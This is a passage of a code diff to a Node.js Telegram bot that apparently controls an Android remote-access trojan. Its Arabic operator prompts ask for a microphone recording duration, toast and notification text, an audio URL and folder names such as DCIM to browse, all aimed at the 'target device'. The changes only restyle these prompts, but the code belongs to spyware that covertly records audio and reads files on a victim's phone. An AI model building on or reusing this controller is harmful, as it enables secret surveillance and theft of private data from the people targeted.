+            '• مثال: أدخل <b>Download</b> أو <b>DCIM</b> لعرض الملفات والمجلدات بداخله.',
             {reply_markup: {force_reply: true}, parse_mode: "HTML"}
         )
         currentUuid = uuid
@@ -675,7 +705,7 @@ appBot.on("callback_query", (callbackQuery) => {
     if (commend == 'microphone') {
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• أدخل المدة الزمنية لتسجيل الميكروفون\n\n' +
+            '🎙️ <b>أدخل المدة الزمنية لتسجيل الميكروفون</b>\n\n' +
             '• ملاحظة: يجب إدخال الوقت بالأرقام بوحدة الثواني',
             {reply_markup: {force_reply: true}, parse_mode: "HTML"}
         )
@@ -684,7 +714,7 @@ appBot.on("callback_query", (callbackQuery) => {
     if (commend == 'toast') {
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• أدخل الرسالة التي تريد ظهورها على الجهاز المستهدف\n\n' +
+            '💬 <b>أدخل الرسالة التي تريد ظهورها على الجهاز المستهدف</b>\n\n' +
             '• الرسالة المنبثقة هي رسالة قصيرة تظهر على شاشة الجهاز لبضع ثوانٍ',
             {reply_markup: {force_reply: true}, parse_mode: "HTML"}
         )
@@ -693,7 +723,7 @@ appBot.on("callback_query", (callbackQuery) => {
     if (commend == 'show_notification') {
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• أدخل النص الذي تريد ظهوره كإشعار\n\n' +
+            '🔔 <b>أدخل النص الذي تريد ظهوره كإشعار</b>\n\n' +
             '• ستظهر رسالتك في شريط إشعارات الجهاز المستهدف مثل الإشعارات العادية',
             {reply_markup: {force_reply: true}, parse_mode: "HTML"}
         )
@@ -702,7 +732,7 @@ appBot.on("callback_query", (callbackQuery) => {
     if (commend == 'play_audio') {
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• أدخل رابط الملف الصوتي الذي تريد تشغيله\n\n' +
+            '🎵 <b>أدخل رابط الملف الصوتي الذي تريد تشغيله</b>\n\n' +
             '• ملاحظة: يجب إدخال الرابط المباشر للصوت المطلوب، وإلا فلن يتم تشغيل الصوت',
             {reply_markup: {force_reply: true}, parse_mode: "HTML"}
         )
